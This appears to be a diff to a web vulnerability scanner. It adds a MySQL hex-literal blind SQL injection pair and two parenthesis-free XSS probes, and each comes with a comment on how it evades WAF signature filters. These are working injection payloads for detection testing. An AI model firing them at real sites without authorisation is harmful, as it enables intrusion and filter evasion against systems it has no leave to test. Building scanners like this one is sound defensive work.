@@ -45,6 +45,12 @@ const BOOLEAN_PAIRS = [
   // column name keeps the query valid (baseline page), a nonsense column
   // errors out. Slips past WAFs that signature-block 1=1 tautologies.
   ["' AND id='1", "' AND aegis_nosuchcol='1"],
+  // community 2026-12-28: SQL hex-literal blind oracle (UBIKA WAAP Gateway
+  // CVE-2026-149359, Dec 18 2026) — the WAF decoding engine did not decode
+  // SQL hexadecimal literal notation, so 0x61 ('a') reached the app unseen
+  // by signatures. MySQL evaluates 0x61=0x61 TRUE, 0x61=0x62 FALSE; no
+  // quoted tautology for a signature filter to match.
+  ["' AND 0x61=0x61-- -", "' AND 0x61=0x62-- -"],
 ];
 
 // canary-based UNION confirmation: {cols, build(canary)}
@@ -290,9 +296,21 @@ const XSS_PROBES = [
   // </textarea> hidden in this title attribute ends it and the trailing
   // img becomes live (same research).
   { name: "mxss-textarea-title", t: '<img title="</textarea><img src=x onerror={C}>">', kinds: ["tag"] },
+  // --- community additions 2026-12-28 (web-indexed writeup roundup) ---
+  // Tagged-template javascript: URI: prompt`...` calls prompt with no
+  // parentheses, so WAFs signature-matching alert(/prompt( miss it
+  // (Synack "DOM XSS Filter Bypass: Three Filters, One Payload",
+  // Nov 10 2026: javascript:prompt`...${origin}`).
+  { name: "js-uri-template-tag", t: '<a href="javascript:prompt`{C}`">click</a>', kinds: ["tag"] },
+  // Parenthesis-free event-prototype toString swap: onload rewires
+  // Event.prototype.toString to itself and returns the canary, so when
+  // pageshow fires alert(event) the browser stringifies via onload and
+  // shows the canary — no call parentheses anywhere (PortSwigger
+  // Research, "XSS golfing with AI", Dec 22 2026).
+  { name: "svg-onpageshow-tostring", t: "<svg/onload=Event.prototype.toString=onload;onpageshow=alert;return'{C}'>", kinds: ["tag"] },
 ];
 
-const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 50 };
+const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 52 };
 
 /* ------------------------------------------------------------------ */
 /* SSTI — distinctive-math probes (detection only)                     */
